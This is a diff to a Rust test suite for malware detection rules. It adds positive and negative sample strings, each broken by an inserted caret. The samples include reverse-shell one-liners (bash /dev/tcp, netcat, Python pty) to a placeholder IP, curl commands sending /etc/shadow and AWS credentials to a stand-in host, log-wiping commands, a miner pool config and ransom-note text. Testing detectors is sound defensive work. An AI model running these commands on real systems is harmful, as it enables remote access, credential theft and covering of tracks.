@@ -22,6 +22,8 @@ enum Header {
     MachO,
     /// Universal (fat) Mach-O: the bytes CA FE BA BE.
     Fat,
+    /// A JSON document that opens with `{`, a newline and two spaces.
+    JsonOpen,
 }
 
 /// A buffer built from `parts` that `rule` must match. With `singles`, each
@@ -417,6 +419,103 @@ const POSITIVES: &[Positive] = &[
             "sed -i 's/#PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_con^fig",
         ],
     ),
+    // Round 3: shapes the bounded rules must still match.
+    pos(
+        "Linux_CryptoMiner_XMRig",
+        Header::JsonOpen,
+        &["\"donate-le^vel\": 1,", "\"url\": \"pool.hashvault.p^ro:443\","],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["sh -i >& /dev/t^cp/198.51.100.7/4444 0>&1"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["exec 196<>/dev/t^cp/198.51.100.7/4444; sh <&196 >&196 2>&196"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|n^c 198.51.100.7 4444 >/tmp/f"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["n^c -e /bin/sh 198.51.100.7 4444"],
+    ),
+    pos_single(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &["nca^t 198.51.100.7 4444 -e /bin/bash"],
+    ),
+    pos(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "s=socket.socket();s.connect((\"198.51.100.7\",4444))",
+            "os.dup2(s.file^no(),0); os.dup2(s.file^no(),1); os.dup2(s.file^no(),2)",
+            "pty.sp^awn(\"/bin/bash\")",
+        ],
+    ),
+    pos(
+        "Linux_Log_Cleaner",
+        Header::Text,
+        &["echo 0>/var/log/w^tmp", "echo 0>/var/log/sec^ure", "history ^-c"],
+    ),
+    // Options before the upload flag: 27 bytes between "curl " and "-F ",
+    // inside the 40-byte window.
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["curl -s -k -X POST -H \"X-Id: 1\" -F \"f=@/etc/sha^dow\" http://203.0.113.9/u"],
+    ),
+    pos_single(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &["curl -s --data-binary @/root/.aws/cred^entials http://203.0.113.9/u"],
+    ),
+    // Ransom notes, written from public descriptions of each family's
+    // wording.
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "All your files have been encry^pted due to a security problem with your PC.\nWrite to us. You have to pay for decryption in Bitc^oins.",
+        ],
+    ),
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "~~~ You have been attacked ~~~\n>>>> Your data are stolen and encry^pted\nThe data will be published on our site http://xyzxyz.on^ion if you do not pay.",
+        ],
+    ),
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &["Ooops, your important files are encry^pted.\nSend $300 worth of bitc^oin to this address."],
+    ),
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "---=== Welcome. Again. ===---\nYour files are encry^pted, and currently unavailable.\nDownload and install TOR brow^ser and open the site.",
+        ],
+    ),
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &["All of your files are currently encry^pted.\nTOR VERSION: download and install TOR Brow^ser first."],
+    ),
+    pos_single(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "ATTENTION!\nDon't worry, you can return all your files!\nAll your files like pictures, databases, documents and other important are encrypted with strongest encry^ption and unique key.",
+        ],
+    ),
     // linux_trojan.yar
     pos(
         "Linux_Trojan_Cobalt_Strike_Beacon",
@@ -738,6 +837,51 @@ const IMPORT_LIBRARY: &[&str] = &[
 ];
 
 const NEGATIVES: &[Negative] = &[
+    // Round 3.
+    // Linux_Trojan_Symbiote: $lib* used to select $libc* too.
+    neg("Linux_Trojan_Symbiote", Header::Text, &["hide_t^cp6", "fop^en"]),
+    // Linux_CryptoMiner_XMRig: a mining-pool API answer, same opening bytes.
+    neg(
+        "Linux_CryptoMiner_XMRig",
+        Header::JsonOpen,
+        &["\"coin\": \"XMR\",", "\"algo\": \"random^x\",", "\"hashrate\": 1200"],
+    ),
+    // Linux_Reverse_Shell: the bash and netcat manuals, the pty docs.
+    neg(
+        "Linux_Reverse_Shell",
+        Header::Text,
+        &[
+            "exec 3<>/dev/t^cp/host/port",
+            "sh -i >& /dev/t^cp/host/port",
+            "pty.sp^awn(\"/bin/bash\")",
+        ],
+    ),
+    neg("Linux_Reverse_Shell", Header::Text, &["n^c -e /bin/sh host port"]),
+    // XPlat_Data_Exfiltration: a download, then a passwd lookup on the next
+    // line, within the window.
+    neg(
+        "XPlat_Data_Exfiltration",
+        Header::Text,
+        &[
+            "curl -s https://example.com/install.sh -o i.sh",
+            "grep -q builder /etc/pas^swd || useradd builder",
+        ],
+    ),
+    // Ransomware_Generic_Strings: Tor Browser's help text, a security blog,
+    // and a native program that carries a note phrase as data.
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::Text,
+        &[
+            "Tor Brow^ser lets you visit .on^ion sites.",
+            "Ransomware encrypts files and demands bitc^oin.",
+        ],
+    ),
+    neg(
+        "Ransomware_Generic_Strings",
+        Header::MachO,
+        &["Your files are encry^pted", "bitc^oin"],
+    ),
     // Windows rules on import libraries and binding sources.
     neg(ANY, Header::Text, IMPORT_LIBRARY),
     // Backdoor_Reverse_Shell: Rust std for Windows, CPython subprocess.py.
@@ -1683,6 +1827,7 @@ fn header_bytes(header: Header) -> Vec<u8> {
             h.resize(32, 0);
             h
         }
+        Header::JsonOpen => b"{\n  ".to_vec(),
     }
 }
 
